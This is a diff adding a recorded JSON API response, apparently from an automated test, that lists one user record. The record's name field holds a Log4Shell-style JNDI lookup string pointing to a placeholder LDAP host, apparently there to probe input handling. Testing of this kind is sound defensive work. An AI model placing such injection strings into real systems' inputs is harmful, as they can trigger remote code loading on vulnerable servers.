@@ -1,0 +1,25 @@
+HTTP 200
+date: Tue, 22 Dec 2026 08:06:53 GMT
+server: uvicorn
+content-length: 209
+content-type: application/json
+x-content-type-options: nosniff
+x-frame-options: DENY
+cache-control: no-store
+x-request-id: e92d88fbf8cf429fb407e519f69b7efd
+
+{
+  "items": [
+    {
+      "id": 19,
+      "name": "N ${jndi:ldap://x.test/a}",
+      "email": "autotest_34143e9d_gw1_user_24@example.test",
+      "age": 33,
+      "role": "user",
+      "created_at": "2026-12-22T08:06:54.171158+00:00"
+    }
+  ],
+  "page": 1,
+  "size": 10,
+  "total": 1
+}
